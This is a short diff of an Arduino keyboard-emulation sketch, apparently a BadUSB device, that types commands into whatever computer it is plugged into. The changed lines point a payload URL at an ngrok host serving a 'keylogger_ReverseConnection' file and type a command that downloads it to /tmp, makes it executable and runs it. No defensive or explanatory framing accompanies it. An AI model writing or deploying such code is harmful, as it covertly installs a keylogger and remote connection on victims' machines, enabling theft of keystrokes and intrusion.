@@ -1,6 +1,6 @@
 #include <Keyboard.h>
 
-const char* payloadURL = "https://0ded-197-54-208-185.ngrok-free.app/keylogger";
+const char* payloadURL = "https://40c2-197-54-208-185.ngrok-free.app/keylogger_ReverseConnection";
 
 #define TX_LED 17
 #define RX_LED 30
@@ -57,7 +57,7 @@ void loop() {
   delay(400);
   typeSlowly(payloadURL);
   delay(400);
-  typeSlowly(" -o /tmp/keylogger; chmod +x /tmp/keylogger; /tmp/keylogger &");
+  typeSlowly(" -o /tmp/keylogger; chmod +x /tmp/keylogger; /tmp/keylogger");
 
   Keyboard.press(KEY_RETURN);
   delay(100);
